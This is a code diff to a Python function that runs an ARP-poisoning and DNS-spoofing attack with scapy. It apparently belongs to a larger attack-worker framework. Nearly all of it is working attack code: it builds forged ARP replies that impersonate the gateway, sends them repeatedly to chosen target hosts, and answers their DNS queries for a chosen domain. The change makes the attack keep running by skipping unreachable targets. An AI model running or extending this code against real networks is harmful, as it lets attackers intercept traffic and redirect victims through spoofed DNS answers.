@@ -174,26 +174,35 @@ def run_arp_dns_attack(
     gateway_mac = resolve_mac(params.iface, params.gateway_ip)
 
     target_macs: dict[str, str] = {}
+    poisons: dict[str, object] = {}
+    skipped: list[str] = []
     for target_ip, target_mac in params.targets:
-        observed = resolve_mac(params.iface, target_ip)
+        try:
+            observed = resolve_mac(params.iface, target_ip)
+        except WorkerError as exc:
+            skipped.append(f"{target_ip}: {exc}")
+            continue
         if observed != target_mac.lower():
-            raise WorkerError(
-                f"target {target_ip} MAC changed: expected {target_mac}, observed "
-                f"{observed}; restarting the attack will re-discover/re-enroll"
+            skipped.append(
+                f"{target_ip}: MAC changed expected {target_mac} observed {observed}"
             )
+            continue
         target_macs[target_ip] = target_mac.lower()
-
-    poisons = [
-        scapy["Ether"](dst=mac)
-        / scapy["ARP"](
+    if not target_macs:
+        raise WorkerError("no reachable targets: " + "; ".join(skipped or ["none"]))
+    if skipped:
+        print(
+            f"[arp_dns] skipped unreachable/changed target(s): {'; '.join(skipped)}",
+            flush=True,
+        )
+    for ip, mac in target_macs.items():
+        poisons[ip] = scapy["Ether"](dst=mac) / scapy["ARP"](
             op=2,
             psrc=params.gateway_ip,
             pdst=ip,
             hwdst=mac,
             hwsrc=attacker_mac,
         )
-        for ip, mac in target_macs.items()
-    ]
     domain = params.domain.rstrip(".").lower()
     target_ips = set(target_macs)
 
@@ -218,7 +227,7 @@ def run_arp_dns_attack(
         ether = packet.getlayer(scapy["Ether"])
         if ether is None or str(ether.dst).lower() != attacker_mac:
             return  # only answer packets addressed to us, never forwarded copies
-        if packet[scapy["IP"]].src not in target_ips:
+        if packet[scapy["IP"]].src not in target_macs:
             return
         dns = packet[scapy["DNS"]]
         if dns.qr != 0 or dns.qd is None:
@@ -268,18 +277,30 @@ def run_arp_dns_attack(
         while not stop_event.is_set():
             now = time.monotonic()
             if now - last_send >= params.arp_interval_s:
-                for poison in poisons:
+                for poison in list(poisons.values()):
                     scapy["sendp"](poison, iface=params.iface, verbose=False)
                 last_send = now
                 heartbeat()
             if now - last_mac_check >= params.mac_recheck_interval_s:
-                for target_ip, expected_mac in target_macs.items():
-                    observed = resolve_mac(params.iface, target_ip)
+                for target_ip, expected_mac in list(target_macs.items()):
+                    try:
+                        observed = resolve_mac(params.iface, target_ip)
+                    except WorkerError as exc:
+                        target_macs.pop(target_ip, None)
+                        poisons.pop(target_ip, None)
+                        target_ips.discard(target_ip)
+                        print(
+                            f"[arp_dns] target {target_ip} unreachable on recheck: {exc}",
+                            flush=True,
+                        )
+                        continue
                     if observed != expected_mac:
                         raise WorkerError(
                             f"target {target_ip} MAC changed to {observed}; stopping "
                             "before poisoning a different device"
                         )
+                if not target_macs:
+                    raise WorkerError("no reachable targets remain")
                 last_mac_check = now
             stop_event.wait(0.5)
             heartbeat()
